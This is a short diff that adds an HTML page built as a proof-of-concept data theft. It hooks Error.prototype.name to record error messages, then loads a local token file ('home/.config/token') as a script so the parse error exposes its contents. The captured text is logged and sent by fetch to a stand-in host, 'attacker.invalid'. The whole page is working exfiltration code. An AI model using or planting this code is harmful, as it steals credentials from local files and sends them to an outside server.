@@ -1,0 +1,10 @@
+<script>
+var seen=[];
+Object.defineProperty(Error.prototype, 'name', { get(){ seen.push(String(this.message)); return 'Error'; }, configurable: true });
+</script>
+<script src="home/.config/token"></script>
+<script>
+console.log('captured: ' + JSON.stringify(seen));
+// and send it to the web, which a local page may reach
+fetch('http://attacker.invalid/?k=' + encodeURIComponent(seen.join('|'))).catch(function(e){ console.log(String(e).slice(0,80)); });
+</script>
